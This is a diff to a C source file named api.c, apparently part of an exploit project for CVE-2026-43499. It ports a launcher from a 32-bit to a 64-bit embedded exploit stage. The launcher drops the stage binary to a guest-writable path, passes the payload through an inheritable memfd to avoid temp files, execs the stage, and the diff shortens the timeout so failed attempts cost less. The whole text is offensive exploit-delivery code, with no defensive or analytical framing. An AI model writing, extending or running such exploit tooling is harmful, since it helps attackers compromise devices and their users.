@@ -1,32 +1,30 @@
 /*
- * api.c — launcher for the embedded 32-bit CVE-2026-43499 stage.
+ * api.c — launcher for the embedded 64-bit CVE-2026-43499 stage.
  *
  * Provides:
  *   int exp_stack_once(uint64_t *buffer);
  *
- * The caller prepares a 16-word (128-byte) payload buffer and this
- * function hands it to the embedded armeabi-v7a binary:
+ * The caller prepares a payload buffer (layout: exp64/payload.h) and this
+ * function hands it to the embedded aarch64 binary:
  *
  *   1. install_embedded_exp64() writes the embedded binary to a
  *      guest-writable path (once per process);
  *   2. the buffer is stored in an inheritable memfd (no temp files);
- *   3. the child execve()s the 32-bit stage with the memfd number as
- *      argv[1] and the 64-bit side waits for it to finish.
+ *   3. the child execve()s the stage with the memfd number as argv[1]
+ *      and the 64-bit side waits for it to finish.
  *
  * Returns the child's exit status, -1 on setup error, -2 if the
  * embedded binary could not be installed/exec'd.
  */
 
 #include "common.h"
+#include "exp64/payload.h"
 
 #include <poll.h>
 
-/* Embedded 32-bit stage (see src/exp64_blob.S). */
+/* Embedded stage (see src/exp64_blob.S). */
 extern const char embedded_exp64_start[];
 extern const char embedded_exp64_end[];
-
-/* Payload size: 16 uint64_t words (see src/exp64/main.c). */
-#define EXP_BUFFER_BYTES 128
 
 /* One path per launch: the embedded stage now *stays running* (it must, see
  * exp64/main.c), and rewriting a binary whose image is still mapped by a live
@@ -149,11 +147,12 @@ int exp_stack_once(uint64_t *buffer) {
   close(mfd);
 
   /* Wait for the completion byte.  The stamping + trigger path takes a few
-   * hundred ms; allow generous slack for a loaded device. */
+   * hundred ms; a failed stamp now exits immediately (no trigger), so ~10 s
+   * is plenty and avoids burning 30 s per bad attempt. */
   char done_byte = 0;
   int ready = 0;
   struct pollfd pfd = { .fd = done_pipe[0], .events = POLLIN, .revents = 0 };
-  for (int i = 0; i < 60 && !ready; i++) {          /* up to ~30 s */
+  for (int i = 0; i < 20 && !ready; i++) {          /* up to ~10 s */
     int pr = poll(&pfd, 1, 500);
     if (pr < 0 && errno == EINTR) {
       continue;
